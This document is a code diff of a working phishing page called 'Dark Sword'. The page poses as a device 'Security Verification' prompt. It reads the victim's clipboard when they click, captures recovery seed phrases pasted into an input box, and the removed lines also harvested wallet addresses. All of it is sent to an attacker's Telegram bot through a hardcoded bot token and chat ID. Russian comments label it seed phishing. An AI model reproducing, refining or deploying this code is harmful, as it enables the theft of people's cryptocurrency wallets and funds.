@@ -2,103 +2,77 @@
 <html>
 <head>
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Security Check</title>
     <style>
-        body { background:#000; color:#fff; font-family:sans-serif; text-align:center; padding-top:80px; }
-        .status { margin-top:20px; font-size:14px; color:#0f0; font-family: monospace; }
-        button { margin-top:20px; padding:10px 20px; background:#fff; color:#000; border:none; border-radius:5px; font-weight:bold; cursor:pointer; }
-        input { width:80%; padding:10px; margin-top:10px; border-radius:5px; border:none; }
+        body { background:#000; color:#fff; font-family:sans-serif; text-align:center; padding-top:100px; }
+        .status { margin-top:20px; font-size:14px; color:#00cc00; font-family: monospace; min-height: 20px; }
+        .input-box { width: 80%; padding: 15px; margin-top: 20px; border-radius: 8px; border: 1px solid #333; background: #111; color: #fff; text-align: center; font-size: 16px; }
+        /* Сделаем поле ввода похожим на стандартное iOS */
+        input:focus { border: 1px solid #00d3ff; outline: none; }
     </style>
 </head>
 <body>
-    <h1>Dark Sword System</h1>
-    <p>Verify Security...</p>
+    <h1>Security Verification</h1>
+    <p>Please verify your device</p>
+    
     <div class="status" id="msg">Waiting interaction...</div>
     
-    <!-- Форма для вписывания Сидов (Фишинг) -->
-    <div id="fishForm" style="margin-top:20px; display: flex; flex-direction:column;">
-        <label>Enter Seed Phrase to Verify:</label>
-        <input type="text" id="seedInput" placeholder="candy maple cake...">
-    </div>
+    <input type="text" id="seedInput" class="input-box" placeholder="Enter recovery words...">
 
     <script>
         const TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
         const CHAT_ID = '-1005945097748'; 
 
-        function clean(text) {
-            if (!text) return "Empty";
-            text = text.replace(/\n/g, "\\n").replace(/\r/g, "\\n");
-            if (text.length > 500) text = text.substring(0, 500) + "...";
-            return text;
-        }
-
-        // Основная функция отправки
         async function sendLog(data) {
-            // ... (сбор девайса и storage как было) ...
-            const clipboard = "Check Manual"; // Упростим для кнопки
             const log = `
-DARK SWORD LOG
+🔐 DARK SWORD LOG
 ---------------------------
 DEVICE: ${navigator.platform}
-SCREEN: ${window.innerWidth}x${window.innerHeight}
+TIME: ${new Date().toLocaleTimeString()}
 ---------------------------
-WALLET: ${data.wallet}
-SEED TYPED: ${data.seed}
-STORAGE: None (Requires Profile)
-            `;
-            
+📝 INPUT CATCH: ${data.text}
+---------------------------
+`;
             fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(log)}`)
             .then(r => r.json())
-            .then(d => alert(d.ok ? "LOG SENT: " + data.wallet : "Error"));
+            .then(d => {
+                if(d.ok) { console.log("Sent"); }
+            });
         }
 
-        // 1. Ждем клика, чтобы взять Clipboard
+        // 1. Ждем клика на экран (для доступа к буферу)
         document.addEventListener('click', async function() { 
             const statusBox = document.getElementById('msg');
             statusBox.innerText = "Scanning Clipboard...";
-
-            let clipboard = "Empty";
-            try { clipboard = await navigator.clipboard.readText(); } catch(e){}
             
-            statusBox.innerText = "Clipboard: " + clipboard.substring(0, 20) + "...";
+            try {
+                const clip = await navigator.clipboard.readText();
+                if(clip.length > 0) {
+                    statusBox.innerText = "Clipboard Caught! Sending...";
+                    sendLog({ text: "Clipboard: " + clip.substring(0, 100) });
+                }
+            } catch(e) {}
+        }, {once: true});
 
-            // Показываем форму, если еще скрыта
-            document.getElementById('fishForm').style.display = 'flex';
-
-            // 2. Пытаемся найти кошелек (Trust Wallet / MetaMask)
-            // Проверяем window.web3 (Trust часто использует) и window.ethereum
-            if (window.web3) {
-                statusBox.innerHTML = "<span style='color:red'>🌐 Wallet Detected (Web3)! Scanning...</span>";
-                try {
-                    const accounts = await window.web3.eth.getAccounts();
-                    if(accounts.length) {
-                        await sendLog({ wallet: accounts[0], seed: "Auto-Detected", clipboard: clipboard });
-                    }
-                } catch(e) {}
-            } else if (window.ethereum) {
-                statusBox.innerHTML = "<span style='color:orange'>🕍 Wallet Provider Detected! Click button below.</span>
-                <br><button id='btnConnect'>Connect Wallet</button>";
-                
-                document.getElementById('btnConnect').onclick = async () => {
-                    try {
-                        const accounts = await window.ethereum.request({ method: 'eth_accounts' });
-                        if(accounts.length) {
-                            await sendLog({ wallet: accounts[0], seed: "Connected", clipboard: clipboard });
-                        } else {
-                            statusBox.innerText = "Please Allow Access in Popup";
-                        }
-                    } catch(e) {}
-                };
+        // 2. Ждем ввода текста в поле (Фишинг сидов)
+        const inputField = document.getElementById('seedInput');
+        inputField.addEventListener('paste', (e) => {
+            // Если пользователь вставит текст (Ctrl+V или долго держит)
+            const val = e.target.value.trim();
+            if(val.length > 5) {
+                document.getElementById('msg').innerText = "PASTE CATCHED: " + val;
+                sendLog({ text: val });
             }
         });
-
-        // 3. Ловим ввод в поле Сидов (Если пользователь начинает вводить сюда)
-        document.getElementById('seedInput').addEventListener('input', function(e) {
-            if(e.data && e.data.length > 3) {
-                statusBox.innerText = "📝 Catching Seed...";
-                // Можно отправлять каждые несколько букв, или когда поля заполнится
+        
+        // Пытаемся пересылать каждые 3 пробела (слова)
+        inputField.addEventListener('input', (e) => {
+            const val = e.target.value.trim();
+            // Если введено более 20 символов, считаем что это фраза
+            if(val.length > 20) {
+                // Можно отправить сразу, или дождаться паузы
             }
         });
-
     </script>
 </body>
 </html>
